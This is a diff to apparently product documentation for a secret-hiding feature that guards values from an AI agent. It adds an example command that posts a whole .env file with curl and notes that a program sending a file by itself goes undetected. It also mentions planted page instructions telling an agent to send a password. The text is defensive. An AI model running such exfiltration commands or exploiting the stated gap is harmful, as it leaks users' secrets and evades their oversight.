@@ -114,9 +114,11 @@ commands, servers reached over SSH, pages and databases alike.
 - **How the value goes back.** The model writes the name into a command, a file or a form, and the app puts the value in
   place. A file that already holds the value gets it silently. Anything else asks you first: which secret, and where to.
   The answer is kept for that secret and that address; a new address asks again, and full access does not answer for
-  you. So a page that tells the agent to send your password somewhere gets a card, not the password.
+  you. So a page that tells the agent to send your password somewhere gets a card, not the password. A command that
+  sends a whole file with a secret in it (`curl -d @.env https://…`) asks the same.
 - **What it does not do.** A value you have not written down is not hidden. Nor is one that a program changed beyond
-  recognition: encrypted, cut in pieces, spelled backwards. A secret hides a value from an agent that works in good
+  recognition: encrypted, cut in pieces, spelled backwards. A program that reads the file by itself and sends it is
+  not seen either: only what stands in the command is. A secret hides a value from an agent that works in good
   faith and from instructions planted in what it reads; to keep a file from an agent that looks for a way around, use a
   lock with the strict mode.
 
